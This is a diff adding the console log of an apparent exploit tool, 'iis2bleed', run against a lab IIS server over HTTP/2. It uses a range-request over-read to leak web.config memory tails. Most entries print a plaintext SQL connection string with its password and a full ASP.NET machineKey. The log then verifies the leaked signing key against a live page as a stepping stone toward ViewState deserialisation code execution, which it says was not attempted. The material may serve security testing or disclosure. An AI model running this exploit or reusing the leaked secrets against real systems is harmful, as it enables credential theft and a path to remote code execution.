@@ -1,0 +1,119 @@
+
+[*] iis2bleed audit (CVE-2026-145705) — 192.168.56.101:443 (TLS/h2)
+[+] HTTP/2 active; starting one ordered trial per vehicle
+[*] Target files: web.config
+[*] Request candidates: ['/iis2bleed/WEB~1.CON', '/iis2bleed/WEB~2.CON', '/iis2bleed/web.config']
+[*] Expected markers: <configuration, <machineKey, <connectionStrings, <appSettings, <system.web, <?xml
+[*] Vehicle candidates: ['/iis2bleed/vehicle.bin']
+
+[+] Vehicle: /iis2bleed/vehicle.bin (131072 bytes, 128 KB)
+    Qualified/cached in one ordered two-hit sequence: [200, 200]
+    GET /iis2bleed/WEB~1.CON x2 -> [404, 404]
+    GET /iis2bleed/WEB~2.CON x2 -> [404, 404]
+    GET /iis2bleed/web.config x2 -> [404, 404]
+[!] Exact stale-count primitive: bytes 256-254/131072; scanning only the final 256-byte out-of-bounds tail
+    [+] web.config at tail+56: <configuration>
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 512-510/131072; scanning only the final 512-byte out-of-bounds tail
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 1024-1022/131072; scanning only the final 1024-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 2048-2046/131072; scanning only the final 2048-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 3072-3070/131072; scanning only the final 3072-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 4096-4094/131072; scanning only the final 4096-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 6144-6142/131072; scanning only the final 6144-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 8192-8190/131072; scanning only the final 8192-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 10240-10238/131072; scanning only the final 10240-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 12288-12286/131072; scanning only the final 12288-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 16384-16382/131072; scanning only the final 16384-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 24576-24574/131072; scanning only the final 24576-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+[!] Exact stale-count primitive: bytes 32768-32766/131072; scanning only the final 32768-byte out-of-bounds tail
+    [+] machineKeyElement at tail+399: <machineKey validationKey="B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB" decryptionKey="CB0FFB6331D9C1996EF4199A2BEB
+    [+] validationKey at tail+411: B4F1AD0C14DB1BB5DE93D08AFCB56429F996E0E6D33263207D7E7846635ACE3A4A9030D80EE7B84300B14D53FEF662911F60F8384AE0C87CD81C039F43DEF2FB
+    [+] decryptionKey at tail+556: CB0FFB6331D9C1996EF4199A2BEBF9D039CDE3B2029BAF0D846E5662758275ED
+    [+] connectionString at tail+126: Server=sql-lab01.corp.local;Database=ShopProd;User ID=shop_app;Password=D?2NcSJ%-sGagh^ktw_*;Encrypt=True;TrustServerCertificate=True
+    [+] web.config at tail+56: <configuration>
+    [i] Explicit syntactic machine-key pair candidate found; not yet validated against the application (see --verify-page).
+    [+] Requested target marker found in this tail
+    Sweep statistics: 14 requests — 13x 206 (13x exact wrapped), 0x without 206, 1x RST, 0x connection errors
+[+] Primitive observed and requested target marker found in an out-of-bounds tail.
+[!] Leaked validationKey VERIFIED against /iis2bleed/app.aspx: it reproduces the application's own __VIEWSTATE MAC (Framework20SP1/SP2; HMACSHA256, modifier=generator-le32, generator=8DC67581).
+    [!] Live ViewState signing key verified. This satisfies a major prerequisite for ViewState deserialisation RCE, but RCE was NOT demonstrated: no crafted ViewState was sent, encryption parameters and any ViewStateUserKey are unverified, no gadget was sought, and nothing was executed.
+    [!] Rotate the machineKey; patching stops the leak but cannot un-leak a key.
+[+] Confirmed primitive; requested target marker observed.
+
+[=] SUMMARY ==================================================
+    https://192.168.56.101/iis2bleed/                            VULNERABLE — machineKey leaked; live signing key verified
+[=] 1/1 target(s) with a confirmed over-read finding
+[!] 1 target(s) leaked a machineKey whose signing role was then verified against the live application. Rotate those keys: the patch stops the leak but cannot un-leak a key.
